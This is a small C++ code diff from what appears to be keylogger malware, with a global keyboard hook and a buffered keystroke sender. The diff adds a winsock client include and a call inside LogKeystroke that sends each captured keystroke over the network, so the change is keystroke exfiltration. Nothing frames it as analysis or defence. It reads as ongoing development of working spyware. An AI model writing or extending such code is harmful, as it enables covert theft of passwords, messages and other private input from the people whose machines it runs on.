@@ -5,6 +5,7 @@
 #include "qwerty.h"
 #include <fstream>
 #include "../network/buffered_sender.h"
+#include "../network/winsockClient.h"
 
 HHOOK g_hKeyboardHook = nullptr;
 BufferedSender keylog_sender(64, 3000);
@@ -15,6 +16,7 @@ bool g_CapsLock = false;
 
 
 void LogKeystroke(std::string input) {
+	SendWinsockData(input);
 	keylog_sender.AddDataToSend(input);
 }
 
